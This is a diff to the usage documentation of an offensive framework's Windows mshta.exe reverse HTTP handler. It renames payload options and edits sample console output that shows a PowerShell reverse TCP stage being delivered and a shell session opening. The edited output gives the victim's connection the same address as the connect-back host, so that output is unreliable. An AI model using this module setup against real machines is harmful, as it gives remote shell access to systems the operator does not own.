@@ -13,21 +13,21 @@ Module Options (exploit/windows/handler/mshta_reverse_http):
  
     Option     Value                                     Required    Description                            
     ------     -----                                     --------    -----------                            
-    BLINDER    no                                        yes         Use Blinder.                           
+    BLINDER    no                                        no          Use Blinder.                           
     LHOST      0.0.0.0                                   yes         Local host to listen on.               
     LPORT      8888                                      yes         Local port to listen on.               
     PAYLOAD    windows/generic/powershell_reverse_tcp    yes         Payload to use.                        
-    SRVHOST    0.0.0.0                                   yes         Local host to start http server on.    
-    SRVPORT    8080                                      yes         Local port to start http server on.    
+    SRVHOST    0.0.0.0                                   yes         Local host to start HTTP server on.    
+    SRVPORT    8080                                      yes         Local port to start HTTP server on.    
     URLPATH    /                                         yes         File path on server.                   
  
  
 Payload Options (windows/generic/powershell_reverse_tcp):
  
-    Option    Value           Required    Description           
-    ------    -----           --------    -----------           
-    CBHOST    192.168.1.95    yes         Connect-back host.    
-    CBPORT    8888            yes         Connect-back port.
+    Option    Value           Required    Description                
+    ------    -----           --------    -----------                
+    RHOST     192.168.1.95    yes         Remote host to connect.    
+    RPORT     8888            yes         Remote port to connect.    
 
 (hsf: exploit: Windows mshta.exe Reverse HTTP Handler)>
 ```
@@ -43,10 +43,10 @@ After this command is executed, we will get the session.
 
 [*] Starting HTTP listener on port 8080...
 [*] Starting TCP listener on port 8888...
-[*] Establishing connection (192.168.1.65:49275 -> 0.0.0.0:8080)...
+[*] Establishing connection (192.168.1.95:49275 -> 0.0.0.0:8080)...
 [*] Sending payload stage (1729 bytes)...
-[*] Establishing connection (192.168.1.65:49276 -> 0.0.0.0:8888)...
-[+] Shell session 0 opened at 2021-12-24 01:38:23 CET!
+[*] Establishing connection (192.168.1.95:49276 -> 0.0.0.0:8888)...
+[+] Shell session 0 opened at 2021-12-24 01:38:23 MSK!
 [+] Exploit module completed!
 (hsf: exploit: Windows mshta.exe Reverse HTTP Handler)>
 ```
